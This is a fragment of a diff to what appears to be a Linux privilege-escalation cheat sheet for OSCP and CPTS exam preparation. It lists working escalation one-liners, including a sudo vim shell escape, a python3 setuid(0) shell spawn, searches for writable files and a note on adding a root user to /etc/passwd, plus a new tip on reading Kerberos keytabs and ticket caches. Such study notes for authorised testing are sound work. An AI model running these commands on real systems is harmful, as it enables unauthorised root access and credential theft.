 # WRITABLE things root might run or read (skip pseudo-filesystems)
 find / -writable -type f 2>/dev/null | grep -vE "^/(proc|sys|run|dev|tmp)"
@@ -1008,7 +1030,7 @@ find / -mmin -10 -type f 2>/dev/null | grep -vE "^/(proc|sys)"
 |`file-write`|you can only write files (add a root user to `/etc/passwd`)|
 |`shell`|the binary can spawn a shell|
 
-```bash
+```
 # ── TARGET MACHINE — common one-liners ────────────────────────
 # sudo
 sudo vim -c ':!/bin/bash'
@@ -1040,6 +1062,7 @@ python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 - **Group-writable counts** — `root:<yourgroup>` on a root-run script is a full vector.
 - **Canary before you wait** — confirm root runs the exact copy you edited.
 - **Credential reuse** — test every found password against `su`, SSH and `sudo -l`.
+- **Linux Kerberos:** check readable keytabs and caches before and after local escalation on a Kerberos-enabled host. A ticket is not a password; check whether the identity grants local privileges or only access to network services → [[#Kerberos credentials on Linux]].
 - **OSCP: linpeas finds, you exploit.** Never rely on a tool's automatic exploitation; do each step by hand and screenshot it for the report.
 - **OSCP: Metasploit is one machine only** — `local_exploit_suggester` counts. Use LES / manual review instead.
 - **CPTS: explain, don't just exploit.** For each privesc, the report should say what was misconfigured, why it gave root, and how to fix it.
